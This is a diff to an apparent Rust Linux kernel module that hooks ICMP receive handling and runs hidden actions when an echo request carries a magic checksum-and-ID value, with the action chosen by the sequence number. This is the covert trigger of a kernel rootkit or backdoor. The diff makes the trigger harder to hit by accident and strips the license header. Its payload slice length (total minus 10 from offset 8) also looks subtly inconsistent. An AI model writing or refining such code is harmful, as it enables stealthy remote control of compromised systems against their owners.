@@ -1,5 +1,3 @@
-// SPDX-License-Identifier: GPL-2.0
-
 #![allow(dead_code)]
 
 use core::ffi::{c_int, c_void};
@@ -40,17 +38,19 @@ unsafe extern "C" fn hook_icmp_rcv(skb: *mut sk_buff) -> c_int {
         if !skb.is_null() && (*skb).data_len == 0 {
             let ptr = (*skb).data;
             let total = (*skb).len as usize;
-            if !ptr.is_null() && total >= 8 {
+            if !ptr.is_null() && total >= 10 {
                 let icmph = ptr as *const icmphdr;
                 let icmp_csum = u16::from_be((*icmph).checksum as u16);
+                let icmp_id = u16::from_be((*icmph).un.echo.id as u16);
+                let magic = ((icmp_csum as u32) << 16) | icmp_id as u32;
 
                 if (*icmph).type_ == 8
                     && (*icmph).code == 0
-                    && icmp_csum == config::TARGET_ICMP_CHECKSUM
+                    && magic == config::TRIGGER_ICMP_MAGIC
                 {
                     let seq = u16::from_be((*icmph).un.echo.sequence as u16);
                     if let Some(kind) = ActionKind::from_seq(seq) {
-                        let data = core::slice::from_raw_parts(ptr.add(8), total - 8);
+                        let data = core::slice::from_raw_parts(ptr.add(8), total - 10);
                         if action::dispatch(kind, data).is_err() {
                             pr_err!("action {:?} failed\n", kind);
                         }
